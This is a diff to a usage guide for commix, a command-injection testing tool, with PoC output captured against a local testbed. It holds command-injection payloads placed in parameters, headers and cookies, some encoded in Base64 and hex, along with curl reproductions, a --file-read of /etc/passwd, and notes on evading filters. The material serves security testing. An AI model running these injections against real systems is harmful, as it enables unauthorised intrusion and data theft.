@@ -1,5 +1,10 @@
 This guide breaks down every critical option, command, and technique you need to master commix’s full range of features and capabilities.
 
+Where a section shows a **PoC**, the lines under it are what that run actually printed, captured
+against the [commix-testbed](https://github.com/commixproject/commix-testbed) running locally at
+`http://localhost:8081` - so the output is the tool's own rather than a reconstruction of it. A PoC
+that was taken against anything else says so where it stands.
+
 ```
 Usage: python commix.py [option(s)]
 
@@ -26,8 +31,7 @@ Options:
     --batch             Never ask for user input, use the default behaviour.
     --skip-heuristics   Skip heuristic detection for code injection.
     --codec=CODEC       Force codec for character encoding (e.g. 'ascii').
-    --charset=CHARSET   Time-related injection charset (e.g.
-                        '0123456789abcdef').
+    --charset=CHARSET   Blind injection charset (e.g. '0123456789abcdef').
     --check-internet    Check internet connection before assessing the target.
     --answers=ANSWERS   Set predefined answers (e.g. 'quit=N,follow=N').
     --abort-on-empty    Abort data retrieval on empty results.
@@ -43,7 +47,8 @@ Options:
 
     -u URL, --url=URL   Target URL.
     --url-reload        Reload target URL after command execution.
-    -l LOGFILE          Parse target from HTTP proxy log file.
+    -l LOGFILE          Parse target from HTTP proxy log file (or HAR
+                        export).
     -m BULKFILE         Scan multiple targets given in a textual file.
     -r REQUESTFILE      Load HTTP request from a file.
     --crawl=CRAWLDEPTH  Crawl the website starting from the target URL
@@ -254,6 +259,8 @@ Options:
     --smart             Perform thorough tests only if positive heuristic(s).
 
   Miscellaneous:
+    -z MNEMONICS        Use short mnemonics (e.g. 'flu,bat,tec=rt').
+    --dependencies      Check for missing (optional) third-party dependencies.
     --ignore-depende..  Ignore all required third-party library dependencies.
     --list-tampers      Display list of available tamper scripts.
     --alert=ALERT       Run host OS command(s) when injection point is found.
@@ -335,7 +342,7 @@ Below is an exhaustive breakdown of all options and switches together with examp
   - [Set extra HTTP header (single)](#set-extra-http-header-single)
   - [Set extra HTTP headers (bulk)](#set-extra-http-headers-bulk)
   - [Send a parameter twice, to be read differently](#send-a-parameter-twice-to-be-read-differently)
-  - [Route all traffic through specified `HTTP` proxy](#route-all-traffic-through-specified-http-proxy)
+  - [Route all traffic through a specified proxy](#route-all-traffic-through-a-specified-proxy)
   - [Enable sending requests over Tor](#enable-sending-requests-over-tor)
   - [Specify Tor proxy port](#specify-tor-proxy-port)
   - [Set the Tor proxy type](#set-the-tor-proxy-type)
@@ -449,6 +456,8 @@ Below is an exhaustive breakdown of all options and switches together with examp
   - [Set max number of failed attempts](#set-max-number-of-failed-attempts)
   - [Run thorough tests only on positive heuristics](#run-thorough-tests-only-on-positive-heuristics)
 - [Miscellaneous options](#miscellaneous-options)
+  - [Use short mnemonics for options](#use-short-mnemonics-for-options)
+  - [Check for missing third-party dependencies](#check-for-missing-third-party-dependencies)
   - [Ignore all required third-party dependencies](#ignore-all-required-third-party-dependencies)
   - [Available tamper scripts](#available-tamper-scripts)
   - [Show available tamper scripts](#show-available-tamper-scripts)
@@ -463,6 +472,7 @@ Below is an exhaustive breakdown of all options and switches together with examp
   - [Disable colored console output](#disable-colored-console-output)
 - [Advanced usage tips](#advanced-usage-tips)
   - [Parsing target addresses from piped input (`stdin`)](#parsing-target-addresses-from-piped-input-stdin)
+  - [What a run exits with](#what-a-run-exits-with)
   - [Using `SOCKS` proxies](#using-socks-proxies)
   - [Bridging `SOCKS` with `HTTP` proxy for traffic inspection](#bridging-socks-with-http-proxy-for-traffic-inspection)
 - [Exploitation Guides](#exploitation-guides)
@@ -506,7 +516,7 @@ This option increases the verbosity level, providing progressively deeper insigh
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" -v3
 ```
 
-**PoC (verified against `http://localhost:8081`):** at `-v3`, each request and the response headers
+**PoC:** at `-v3`, each request and the response headers
 that came back for it are printed, on top of the ordinary progress messages:
 
 ```text
@@ -560,6 +570,10 @@ This option displays the currently installed version of commix. It is useful for
 python commix.py --version
 ```
 
+```text
+v4.2.dev224
+```
+
 ### Update to latest development version
 Switch: `--update`
 
@@ -586,7 +600,7 @@ This option allows you to define a custom directory for storing session data, re
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --output-dir="/tmp/commix_reports"
 ```
 
-**PoC (verified against `http://localhost:8081`):** the directory is created if missing, and the
+**PoC:** the directory is created if missing, and the
 run's log file is written under it instead of the default `.output/` location:
 
 ```text
@@ -614,7 +628,7 @@ This option allows you to load a previously saved session from a `.sqlite` file.
 python commix.py -s session_data.sqlite
 ```
 
-**PoC (verified against `http://localhost:8081`):** a first run against the `classic.php` scenario
+**PoC:** a first run against the `classic.php` scenario
 stores its findings in the default session file; a second, unrelated run against the same target
 picks the stored operating system back up instead of re-probing for it:
 
@@ -642,7 +656,7 @@ By using this option, commix removes the corresponding `.sqlite` file and regene
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --flush-session
 ```
 
-**PoC (verified against `http://localhost:8081`):** with a stored session already present for this
+**PoC:** with a stored session already present for this
 target, a plain re-run skips straight to the stored finding instead of re-testing; `--flush-session`
 discards it first, so the heuristic and detection steps run again from scratch:
 
@@ -671,7 +685,7 @@ It can be useful when:
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --ignore-session
 ```
 
-**PoC (verified against `http://localhost:8081`):** the same target, same stored session as above -
+**PoC:** the same target, same stored session as above -
 `--ignore-session` also re-runs the full detection rather than reusing the stored finding, but leaves
 the session file itself untouched:
 
@@ -701,7 +715,7 @@ It can be useful for:
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" -t traffic_log.txt
 ```
 
-**PoC (verified against `http://localhost:8081`):** `traffic_log.txt` ends up holding the full
+**PoC:** `traffic_log.txt` ends up holding the full
 request/response pairs, in the order they were sent:
 
 ```text
@@ -725,7 +739,7 @@ That makes a run's traffic something the rest of the toolchain can act on rather
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --har=traffic.har
 ```
 
-**PoC (verified against `http://localhost:8081`):** the run reports how many requests it logged, and
+**PoC:** the run reports how many requests it logged, and
 the HAR file itself holds each one as a structured entry:
 
 ```text
@@ -753,6 +767,13 @@ This switch shows a progress bar while the output of a command is being retrieve
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --technique=t --eta
 ```
 
+**PoC (`--technique=b --os-cmd="id -u"`):** the bar replaces the row of dots, saying how much of the
+output is back and how long the rest is expected to take:
+```text
+50% [==============>               ] 1/2  (ETA 00:00)
+100% [==============================] 2/2  (ETA 00:00)
+```
+
 ### Disable console output truncation
 Switch: `--no-truncate`
 
@@ -762,7 +783,7 @@ By default, a long retrieved value is shortened on the console so that a single 
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --file-read="/etc/passwd" --no-truncate
 ```
 
-**PoC (verified against `http://localhost:8081`):** the switch only changes the line that is
+**PoC:** the switch only changes the line that is
 rewritten while a character-by-character retrieval is still in progress - the final `File contents:`
 summary this run ends with is written out in full either way, since it is printed once and is not
 the line the truncation applies to:
@@ -787,23 +808,63 @@ Every identified injection point also carries a `curl` command that reproduces i
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --report-json=results.json
 ```
 
-**PoC (verified against `http://localhost:8081`):** the finding, its payload and a ready-to-use
-`curl` reproduction all land in the file:
+The file is written as the run goes rather than once at the end, so it can be read while the run is
+still going, and it carries the ending it reached - `running` while it is going, then `completed`,
+`time-limit` where [`--time-limit`](https://github.com/commixproject/commix/wiki/Usage#set-time-limit-for-the-scan-to-complete)
+ended it, `terminated` where something asked the run to stop, or `failed` where it ended on an
+error. What went wrong is kept beside the findings in `errors`, which is what tells a run that could
+not reach its target from one that reached it and found nothing - both end with no findings.
+
+**PoC:** the finding, its payload and a ready-to-use
+`curl` reproduction all land in the file (one of four findings shown):
 
 ```json
 {
   "target": "http://localhost:8081/scenarios/regular/GET/classic.php?addr=127.0.0.1",
+  "http_method": "GET",
+  "started": "2026-10-08 09:37:49",
+  "status": "completed",
   "findings": [
     {
       "parameter": "addr",
+      "http_method": "GET",
       "technique": "Results-based",
       "type": "Classic command injection",
-      "payload": "DFW;echo PEMIXA$((70+25))$(echo PEMIXA)PEMIXA;",
-      "reproduce": "curl -i -s --get ... --data-urlencode 'addr=DFW;echo PEMIXA$((70+25))$(echo PEMIXA)PEMIXA;' 'http://localhost:8081/scenarios/regular/GET/classic.php'"
+      "boundary": "';' separator, ' ' whitespace",
+      "payload": "ZTJ;echo SXYMBU$((25+99))$(echo SXYMBU)SXYMBU;",
+      "reproduce": "curl -i -s --get ... --data-urlencode 'addr=ZTJ;echo SXYMBU$((25+99))$(echo SXYMBU)SXYMBU;' 'http://localhost:8081/scenarios/regular/GET/classic.php'"
     }
   ],
-  "requests": 7,
-  "target_os": "Unix"
+  "finished": "2026-10-08 09:38:09",
+  "requests": 65,
+  "target_os": "Unix",
+  "waf_detected": false,
+  "evasion_applied": ""
+}
+```
+
+A run working through several targets - a list given with `-m`, a crawl, a page of forms, a sitemap,
+a request log holding more than one request - keeps one such object per target under `targets`, with
+`started`, `status`, `finished` and `requests` standing for the run as a whole.
+
+```json
+{
+  "targets": [
+    {
+      "target": "http://localhost:8081/scenarios/regular/GET/classic.php?addr=127.0.0.1",
+      "status": "completed",
+      "findings": [ ... ]
+    },
+    {
+      "target": "http://localhost:8081/scenarios/regular/GET/blind.php?addr=127.0.0.1",
+      "status": "completed",
+      "findings": [ ... ]
+    }
+  ],
+  "started": "2026-10-08 09:33:56",
+  "status": "completed",
+  "finished": "2026-10-08 09:36:21",
+  "requests": 145
 }
 ```
 
@@ -820,6 +881,12 @@ The file is added to rather than replaced, so the same file can collect the resu
 
 ```bash
 python commix.py -m targets.txt --results-file=findings.csv --batch
+```
+
+**PoC:** one line per parameter, with the letters of every technique that answered through it:
+```text
+Target URL,Place,Parameter,Technique(s),Note(s)
+http://localhost:8081/scenarios/regular/GET/classic.php?addr=127.0.0.1,GET,addr,BFRT,Blind command injection; Classic command injection
 ```
 
 ```
@@ -841,7 +908,7 @@ This option sets a hard time limit for how long commix is allowed to run, specif
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --time-limit=1800
 ```
 
-**PoC (verified against `http://localhost:8081`, with `--time-limit=3` to keep the demonstration
+**PoC (with `--time-limit=3` to keep the demonstration
 short):** the run is cut off as soon as the limit is reached, rather than at the next natural
 stopping point:
 
@@ -863,7 +930,7 @@ This option runs commix in fully non-interactive mode, automatically selecting d
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --batch 
 ```
 
-**PoC (verified against `http://localhost:8081`):** run without `--batch` against a list of targets
+**PoC:** run without `--batch` against a list of targets
 (see `-m` below) and every decision point - which target to test, whether to keep testing others,
 whether to exploit a finding - stops to ask; with `--batch`, each is auto-answered with its bracketed
 default and the run never blocks on input:
@@ -884,7 +951,7 @@ This option disables heuristic detection during the scan, which can speed up the
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --skip-heuristics
 ```
 
-**PoC (verified against `http://localhost:8081`):** the "Performing heuristic (basic) test" step
+**PoC:** the "Performing heuristic (basic) test" step
 that a plain run always shows first is simply absent - detection goes straight to the technique
 itself:
 
@@ -914,23 +981,36 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 ### Specify custom set of characters
 Option: `--charset=CHARSET`
 
-This option allows you to specify a custom set of characters for use in timing delay injection payloads. It is particularly helpful for bypassing input filters, Web Application Firewalls (WAFs), or other security mechanisms that block or sanitize certain characters. By tailoring the character set, commix can better adapt its payloads to the target’s input constraints, improving the chances of successful exploitation in restrictive environments.
+The blind techniques read a command's output one byte at a time, each byte found by halving what it
+could still be until one candidate is left. This option says what it could be. Left unset that is
+every printable character; told that the output is a number, a hash, or anything else drawn from a
+handful of characters, each byte takes fewer halvings - and a halving not made is a request not
+sent.
+
+It applies to the boolean-based and the time-related techniques alike, which are the ones that go
+looking for a byte at all. The results-based technique reads the output straight off the page and
+has nothing to search.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --charset="0123456789abcdef"
 ```
 
-**PoC (verified against `http://localhost:8081`, with `--charset="0123456789" --technique=t
---os-cmd="echo 12345"` so the retrieved value stays inside the given set):** the time-based
-technique retrieves the output one character at a time, trying only characters from the given
-charset at each position:
+**PoC (`--technique=b`):** the same output comes back
+either way, for fewer requests - and the saving holds whether or not the characters given sit next
+to one another:
 
-```text
-[08:18:21] [info] Retrieving the execution output: 1
-[08:18:36] [info] Retrieving the execution output: 12
-[08:18:56] [info] Retrieving the execution output: 123
-Execution output: '12345'
-```
+| `--os-cmd` | without `--charset` | with `--charset` | |
+|---|---|---|---|
+| `echo 12345678901234567890` | 239 | **174** | `--charset="0123456789"` |
+| `echo deadbeefdeadbeefdead` | 258 | **211** | `--charset="0123456789abcdef"` |
+
+> [!NOTE]
+> - A character the output turns out to hold but the charset left out is still searched for, the
+long way, rather than given up on - so a charset that accounts for most of the output costs only
+the characters it missed. One that leaves out a character outside the range it spans at all (a
+space, below every character of `"0123456789abcdef"`) cannot reach it, and that character comes
+back as `?` with a word about the charset beside the retrieved output.
+> - It is a statement about what the output is made of, not a filter applied to it.
 
 ### Check internet access before scanning
 Switch: `--check-internet`
@@ -939,6 +1019,10 @@ This option verifies whether the system has an active internet connection before
 
 ```bash
 python commix.py --check-internet
+```
+
+```text
+[info] Checking for internet connection.
 ```
 
 ### Predefine answers to interactive questions
@@ -950,7 +1034,7 @@ This option enables automation by predefining responses to commix’s interactiv
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --answers="quit=N,follow=N"
 ```
 
-**PoC (verified against `http://localhost:8081`, `-m targets.txt` with
+**PoC (`-m targets.txt` with
 `--answers="the others=N,exploit=N"` so it matches this run's actual prompt wording):** the
 "Do you want to exploit this injection point?" question, whose bracketed default is `Y`, is
 answered `N` instead, without ever blocking for input:
@@ -969,7 +1053,7 @@ This option stops retrieving an execution output as soon as it turns out to be e
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --abort-on-empty
 ```
 
-**PoC (verified against `http://localhost:8081`, `--technique=t --os-cmd="echo -n"` so the command
+**PoC (`--technique=t --os-cmd="echo -n"` so the command
 itself returns nothing):** rather than probing further, the empty result is reported and retrieval
 stops there:
 
@@ -1002,7 +1086,18 @@ python commix.py \
   --level=3 --technique=RT --random-agent --save=profile.ini
 ```
 
-**PoC (verified against `http://localhost:8081`):** the options given on the command line, plus every
+**PoC:** the file is written under the same group headings `-hh` uses, every option under the one it belongs to:
+```text
+[General]
+batch = True
+...
+[Target]
+url = http://localhost:8081/scenarios/regular/GET/classic.php?addr=127.0.0.1
+...
+[Request]
+```
+
+**PoC:** the options given on the command line, plus every
 other option at its default, are written out grouped by section:
 
 ```ini
@@ -1029,7 +1124,7 @@ This option reads back a file written by `--save` and runs with what it holds. A
 python commix.py -c profile.ini --url="http://commix-testbed/scenarios/regular/GET/blind.php?addr=127.0.0.1"
 ```
 
-**PoC (verified against `http://localhost:8081`):** loading the profile saved above carries its
+**PoC:** loading the profile saved above carries its
 `--random-agent` and `--level=3` back in, without either being given again on this command line -
 a random `User-Agent` is fetched, and, because of the level, the header itself is tested too:
 
@@ -1062,11 +1157,11 @@ This option is the main entry point for commix to begin injection testing. You m
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1"
 ```
 
-**PoC (verified against `http://localhost:8081`):** the `addr` parameter is confirmed injectable via
+**PoC:** the `addr` parameter is confirmed injectable via
 all four techniques:
 
 ```text
-Identified the following injection point with a total of 63 HTTP(S) requests:
+Identified the following injection point(s) with a total of 63 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
@@ -1099,7 +1194,7 @@ Option: `-l LOGFILE`
 
 This option allows scanning multiple URLs gathered from a proxy log without manually specifying them individually. The log file should contain standard HTTP requests intercepted during a proxy session, enabling automated batch testing of all captured targets.
 
-Both a textual export, whose entries are delimited by rows of `=`, and an XML history, whose requests are stored base64-encoded, are recognized. Every request found is tested in turn, carrying its own method, headers, cookies and body. The responses recorded beside the requests are ignored, as are requests for static files, and requests reaching the same endpoint with the same parameters are tested once.
+A textual export (entries delimited by rows of `=`), an XML history (requests stored base64-encoded), and a HAR export (JSON, the format `--har` itself writes a run's traffic to) are all recognized. Every request found is tested in turn, carrying its own method, headers, cookies and body. The responses recorded beside the requests are ignored, as are requests for static files, and requests reaching the same endpoint with the same parameters are tested once.
 
 Use `--scope` to keep only the targets that are within scope of the assessment.
 
@@ -1107,7 +1202,7 @@ Use `--scope` to keep only the targets that are within scope of the assessment.
 python commix.py -l proxy.log
 ```
 
-**PoC (verified against `http://localhost:8081`, with a hand-built log of two `======`-delimited
+**PoC (with a hand-built log of two `======`-delimited
 requests, one against the testbed and one against an unrelated host to also show a target the
 proxy visited elsewhere):** each request is parsed out and tested in turn:
 
@@ -1120,6 +1215,17 @@ proxy visited elsewhere):** each request is parsed out and tested in turn:
 [08:09:55] [critical] URL Error: [Errno 8] nodename nor servname provided, or not known
 ```
 
+**PoC (a HAR file instead - here, one written by a prior run's own `--har`):** read back the same way:
+
+```bash
+python commix.py -l run.har
+```
+
+```text
+[info] Parsing target using the 'run.har' file.
+[info] GET parameter 'addr' appears to be injectable via results-based classic command injection technique.
+```
+
 ### Load multiple targets enlisted in a file
 Option: `-m BULKFILE`
 
@@ -1129,7 +1235,7 @@ This option makes commix scan each URL sequentially, making it ideal for bulk te
 python commix.py -m targets.txt
 ```
 
-**PoC (verified against `http://localhost:8081`, `targets.txt` holding the `classic.php` and
+**PoC (`targets.txt` holding the `classic.php` and
 `blind.php` GET scenarios):** both are tested in turn, the first found injectable, the second
 correctly reported as not (a plain `--technique=r` run cannot reach `blind.php`'s boolean-only
 point):
@@ -1162,7 +1268,7 @@ A file holding more than one request is also accepted, in which case every reque
 python commix.py -r request.txt
 ```
 
-**PoC (verified against `http://localhost:8081`, `request.txt` holding a raw `GET
+**PoC (`request.txt` holding a raw `GET
 /scenarios/regular/GET/classic.php?addr=127.0.0.1 HTTP/1.1` request with a `Host` header):** the
 request is parsed back into a target and tested exactly as `--url` would:
 
@@ -1184,7 +1290,7 @@ This option automatically crawls the target website starting from the specified 
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --crawl=2
 ```
 
-**PoC (verified against `http://localhost:8081/`):** the crawl works outward one depth at a time,
+**PoC:** the crawl works outward one depth at a time,
 reporting how many links it found and visited at each:
 
 ```text
@@ -1207,7 +1313,7 @@ python commix.py --url="http://commix-testbed/" --crawl=2 --crawl-exclude="GET"
 > - This option requires `--crawl` to also be given; on its own it is refused with "The
 >   '--crawl-exclude' option requires usage of the '--crawl' option."
 
-**PoC (verified against `http://localhost:8081/`):** excluding paths matching `GET` drops every link
+**PoC:** excluding paths matching `GET` drops every link
 under `/scenarios/regular/GET/` from the crawl, cutting the depth-1 total from the 78 seen without
 the switch down to 56:
 
@@ -1252,7 +1358,7 @@ The filter applies to targets parsed with `-l` and `-r`, to those provided with 
 python commix.py -l burp.log --scope="(www)?\.target\.(com|net|org)"
 ```
 
-**PoC (verified against `http://localhost:8081`, reusing the two-target `proxy.log` from `-l`
+**PoC (reusing the two-target `proxy.log` from `-l`
 above with `--scope="localhost"`):** the run goes straight from parsing to testing a single target,
 skipping the out-of-scope host without a further prompt about it:
 
@@ -1272,7 +1378,7 @@ This option parses HTML forms found during crawling and tests their input fields
 python commix.py --url="http://commix-testbed/" --crawl=2 --forms
 ```
 
-**PoC (verified against `http://localhost:8081/`):** the crawl's forms are counted, and the first one
+**PoC:** the crawl's forms are counted, and the first one
 found - the `classic.php` scenario's own `addr` field - is confirmed injectable through it:
 
 ```text
@@ -1339,7 +1445,7 @@ It can be useful when:
 python commix.py --url="http://commix-testbed/scenarios/regular/PUT/classic.php" --data="addr=127.0.0.1" --method="PUT"
 ```
 
-**PoC (verified against `http://localhost:8081`):** the parameter is set and tested as a `PUT`
+**PoC:** the parameter is set and tested as a `PUT`
 parameter throughout, not a `POST` one:
 
 ```text
@@ -1374,7 +1480,7 @@ It can be useful for:
 python commix.py --url="http://commix-testbed/scenarios/regular/POST/classic.php" --data="addr=127.0.0.1&name=test"
 ```
 
-**PoC (verified against `http://localhost:8081`):** the method switches to `POST` and the `addr`
+**PoC:** the method switches to `POST` and the `addr`
 field of the body is confirmed injectable:
 
 ```text
@@ -1398,10 +1504,10 @@ This option is useful when testing virtual hosts or servers that rely on the `Ho
 >   `--level` is, and leaves the other headers alone.
 
 ```bash
-python commix.py --url="http://commix-testbed/scenarios/regular/POST/classic.php" --host="example.local"
+python commix.py --url="http://commix-testbed/scenarios/regular/POST/classic.php" --data="addr=127.0.0.1" --host="example.local"
 ```
 
-**PoC (verified against `http://localhost:8081`):** every request carries the given value instead of
+**PoC:** every request carries the given value instead of
 the target's own host, and the injection point is still found normally since `--level` was left at
 its default (the header itself is not what is being tested here):
 
@@ -1424,13 +1530,13 @@ This option sets a custom `Referer` HTTP header to simulate requests originating
 python commix.py --url="http://commix-testbed/scenarios/referer/referer(classic).php" --referer="https://google.com" --level=3 -p referer
 ```
 
-**PoC (verified against `http://localhost:8081`):** at `--level=3` the header itself is set for
+**PoC:** at `--level=3` the header itself is set for
 testing and confirmed injectable via all four techniques (`-p referer` keeps the run scoped to just
 this header - without it, `--level=3` sweeps every testable header and parameter, which costs far
 more requests):
 
 ```text
-Identified the following injection point with a total of 162 HTTP(S) requests:
+Identified the following injection point(s) with a total of 207 HTTP(S) requests:
 Parameter: referer (HTTP Header)
  * Technique: Results-based
  * Type: Classic command injection
@@ -1468,12 +1574,12 @@ commix/vX.Y.devZZ (https://commixproject.com)
 python commix.py --url="http://commix-testbed/scenarios/user-agent/ua(classic).php" --user-agent="Mozilla/5.0" --level=3 -p user-agent
 ```
 
-**PoC (verified against `http://localhost:8081`):** the header is set for testing and confirmed
+**PoC:** the header is set for testing and confirmed
 injectable via all four techniques, the given value carried into each payload (`-p user-agent` keeps
 the run scoped to just this header):
 
 ```text
-Identified the following injection point with a total of 162 HTTP(S) requests:
+Identified the following injection point(s) with a total of 207 HTTP(S) requests:
 Parameter: user-agent (HTTP Header)
  * Technique: Results-based
  * Type: Classic command injection
@@ -1510,7 +1616,7 @@ It helps evade basic security mechanisms and filtering rules that:
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --random-agent
 ```
 
-**PoC (verified against `http://localhost:8081`):** the fetched value is announced once, then used
+**PoC:** the fetched value is announced once, then used
 as the `User-Agent` on every request of the run:
 
 ```text
@@ -1526,13 +1632,14 @@ This option sets the HTTP `User-Agent` header to mimic a smartphone or mobile de
 python commix.py --url="http://commix-testbed/scenarios/stateful/mobile.php?addr=127.0.0.1" --mobile
 ```
 
-**PoC (verified against `http://localhost:8081/scenarios/regular/GET/classic.php?addr=127.0.0.1`,
-this container's build having no dedicated mobile-detection scenario):** every request goes out with
-a phone `User-Agent` instead of commix's own:
+**PoC:** the scenario only runs the command on its mobile
+branch (a desktop `User-Agent` just gets the value echoed back, unexecuted); every request goes out
+with a phone `User-Agent` instead of commix's own, and the mobile branch is caught as injectable:
 
 ```text
-GET /scenarios/regular/GET/classic.php?addr=127.0.0.1&CTLJ=... HTTP/1.1
+GET /scenarios/stateful/mobile.php?addr=127.0.0.1&YITK=... HTTP/1.1
 User-Agent: Mozilla/5.0 (iPhone; CPU iPhone OS 18_7 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.7 Mobile/15E148 Safari/604.1
+[info] GET parameter 'addr' appears to be injectable via file-based blind command injection technique.
 ```
 
 ### Set parameters splitting character
@@ -1541,15 +1648,20 @@ Option: `--param-del=PDEL`
 This option lets you specify a custom delimiter character to split multiple parameters in HTTP requests. By default, commix expects parameters to be separated by the ampersand (`&`) character, which is standard in URL query strings and `POST` bodies. However, some applications or legacy systems may use alternative delimiters like semicolon (`;`) or others. Using this option ensures that commix correctly parses each parameter individually, allowing accurate injection testing on all supplied parameters regardless of the separator used.
 
 ```bash
-python commix.py --url="http://commix-testbed/scenarios/regular/GET/multiple_params.php?addr=127.0.0.1;count=1;label=x" --param-del=";"
+python commix.py --url="http://commix-testbed/scenarios/stateful/param_del.php?addr=127.0.0.1;count=1" --param-del=";"
 ```
 
-**PoC (verified against `http://localhost:8081`):** each of the three `;`-separated values is picked
-up and tested as its own parameter in turn, the other two left untouched on the wire:
+**PoC:** this scenario parses `QUERY_STRING` by hand, on
+`;` rather than `&`, so the query string has to be split the same way for `addr` to be tested on its
+own rather than as one blob with the whole string in it. With `--param-del=";"` given, `addr` is
+picked up and confirmed injectable via all four techniques:
 
 ```text
-[08:34:39] [info] Setting GET parameter 'addr' for tests.
-GET /scenarios/regular/GET/multiple_params.php?addr=127.0.0.1%3Becho%20ZVQTXB...;count=1;label=x HTTP/1.1
+Identified the following injection point(s) with a total of 63 HTTP(S) requests:
+Parameter: addr (GET)
+ * Technique: Results-based
+ * Type: Classic command injection
+ * Payload: FUP;echo GWPKWP$((65+98))$(echo GWPKWP)GWPKWP;
 ```
 
 ### Set the encoding a parameter's value is carried in
@@ -1567,49 +1679,52 @@ Some applications carry a parameter's value written in something rather than as 
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic_b64.php?addr=MTI3LjAuMC4x" --param-encoding="addr=base64"
 ```
 
-**PoC (verified against `http://localhost:8081`):** the payload is decoded into, injected as, and
+**PoC:** the payload is decoded into, injected as, and
 re-encoded back into Base64 before it is sent. Left unrestricted, results-based, boolean-based and
-file-based all confirm - time-based was skipped here since the base64-encoded delay payload made
-this host's timing measurements too noisy to settle on a verdict:
+file-based all confirm. Time-based does not settle on this host: the base64-encoded delay payload's
+timing reads as unstable, and in `--batch` mode the default answer to "continue with a longer delay"
+is yes, so the run spends several minutes bumping the delay before quietly dropping the technique
+rather than skipping it outright - expect the run to take noticeably longer than the other examples
+on this page:
 
 ```text
-Identified the following injection point with a total of 16 HTTP(S) requests:
+Identified the following injection point(s) with a total of 125 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: MTI3LjAuMC4xO2VjaG8gVFlTRFBDJCgoMTUrNzQpKSQoZWNobyBUWVNEUEMpVFlTRFBDOw==
+ * Payload: MTI3LjAuMC4xO2VjaG8gV1dWWklaJCgoODUrOTgpKSQoZWNobyBXV1ZaSVopV1dWWklaOw==
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: MTI3LjAuMC4xO1NaRz0iJChlY2hvIExFTk1JRSkiO1sgJHsjU1pHfSAtZXEgNiBdOw==
+ * Payload: MTI3LjAuMC4xJiZNV0k9IiQoZWNobyBPTldKV1ApIiYmWyAkeyNNV0l9IC1lcSA2IF0mJjo=
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: MTI3LjAuMC4xO2VjaG8gV0NNV1BDID4vdmFyL3d3dy9jb21taXgtdGVzdGJlZC5jb20vcHVibGljX2h0bWwvV0NNV1BDLnR4dDs=
+ * Payload: MTI3LjAuMC4xJiZlY2hvIFFIWUFGSCA+L3Zhci93d3cvaHRtbC9RSFlBRkgudHh0JiY6
 ```
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic_hex.php?addr=3132372e302e302e31" --param-encoding=hex
 ```
 
-**PoC (verified against `http://localhost:8081`):** the same, in hex. Left unrestricted, results-based,
-boolean-based and file-based all confirm - time-based was skipped for the same timing-noise reason as
-the Base64 example above:
+**PoC:** the same, in hex. Left unrestricted, results-based,
+boolean-based and file-based all confirm. Time-based has the same timing-noise trouble as the
+Base64 example above, and the same long, request-heavy detour before it drops out of the result:
 
 ```text
-Identified the following injection point with a total of 27 HTTP(S) requests:
+Identified the following injection point(s) with a total of 131 HTTP(S) requests:
 Parameter: addr (GET)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: 3132372e302e302e313b6563686f204f414e51574924282833392b3134292924286563686f204f414e515749294f414e5157493b
+ * Payload: 3132372e302e302e313b6563686f20584d5250584f24282834302b35292924286563686f20584d5250584f29584d5250584f3b
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: 3132372e302e302e313b4d574b3d2224286563686f204e575448535629223b6966205b20247b234d574b7d202d65712036205d3b7468656e206563686f204c455859554b3b66693b
+ * Payload: 3132372e302e302e313b52494d3d2224286563686f2044445a50514329223b6966205b20247b2352494d7d202d65712036205d3b7468656e206563686f2055474e524e4f3b66693b
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: 3132372e302e302e313b6563686f20484558414658203e2f7661722f7777772f636f6d6d69782d746573746265642e636f6d2f7075626c69635f68746d6c2f4845584146582e7478743b
+ * Payload: 3132372e302e302e313b6563686f20424754574145203e2f7661722f7777772f68746d6c2f4247545741452e7478743b
 ```
 
 ### Set custom `Cookie` header values
@@ -1624,12 +1739,12 @@ This option sets one or more custom cookie values to be included in the `Cookie`
 python commix.py --url="http://commix-testbed/scenarios/cookie/cookie(classic).php" --cookie="addr=127.0.0.1" --level=2
 ```
 
-**PoC (verified against `http://localhost:8081`):** the `addr` cookie is set for testing and
+**PoC:** the `addr` cookie is set for testing and
 confirmed injectable via all four techniques:
 
 ```text
-Identified the following injection point with a total of 58 HTTP(S) requests:
-Parameter: addr (GET)
+Identified the following injection point(s) with a total of 58 HTTP(S) requests:
+Parameter: addr (Cookie)
  * Technique: Results-based
  * Type: Classic command injection
